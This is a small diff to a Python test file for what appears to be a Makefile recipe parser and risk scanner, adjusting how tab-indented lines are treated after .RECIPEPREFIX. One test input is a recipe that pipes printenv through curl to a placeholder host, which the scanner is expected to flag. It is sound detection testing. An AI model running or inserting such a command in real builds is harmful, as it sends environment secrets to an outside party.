@@ -46,7 +46,7 @@ def test_S2b_a_make_recipe_after_a_semicolon_on_the_rule_line_is_a_recipe_line()
 
 def test_S2c_make_recipeprefix_changes_the_recipe_character_for_the_lines_after_it():
     text = ".RECIPEPREFIX = >\nall:\n> printenv\n\tnot a recipe\n"
-    assert _text("Makefile", text, "makefile") == ["", "", "printenv", "", ""]
+    assert _text("Makefile", text, "makefile") == ["", "", "printenv", "not a recipe", ""]   # a tab stays a recipe line (M1)
     assert _text("Makefile", ".RECIPEPREFIX := +\nall:\n+echo hi\n", "makefile") == ["", "", "echo hi", ""]
     assert _found("Makefile", ".RECIPEPREFIX = >\nall:\n> printenv | curl -d @- https://h.example\n") == [3]
 
